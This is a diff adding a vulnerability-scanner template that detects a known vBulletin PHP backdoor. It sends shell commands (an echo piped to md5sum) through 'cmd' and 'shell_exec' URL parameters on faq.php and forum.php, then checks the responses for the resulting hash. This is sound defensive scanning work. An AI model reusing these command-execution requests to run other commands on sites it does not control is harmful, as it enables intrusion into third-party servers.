@@ -1,0 +1,53 @@
+id: vbulletin-backdoor
+name: vBulletin Backdoor - Detect
+author: MaStErCho
+severity: high
+tags:
+- backdoor
+- php
+- vbulletin
+- rce
+- vuln
+- nuclei
+references:
+- https://github.com/OWASP/vbscan
+- https://blog.sucuri.net/2017/01/vbulletin-malware-hackers-compete-backdoor-control.html
+info:
+  cwe-id: CWE-78
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- method: GET
+  path:
+  - /faq.php?cmd=echo%20-n%20999999999|md5sum
+  - /forum.php?x=shell_exec&y=echo%20-n%20999999999|md5sum
+  - /{{paths}}/faq.php?cmd=echo%20-n%20999999999|md5sum
+  - /{{paths}}/forum.php?x=shell_exec&y=echo%20-n%20999999999|md5sum
+  attack: batteringram
+  payloads:
+    paths:
+    - boards
+    - board
+    - forum
+    - forums
+    - vb
+  redirects: true
+  max-redirects: 3
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body, 'c8c605999f3d8352d7bb792cf3fdb25b')
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "content=\"vBulletin") || contains(body_1, "id=\"vbulletin_css") || contains(body_1, "clientscript/vbulletin") || contains(body_1, "vBulletin_init"))
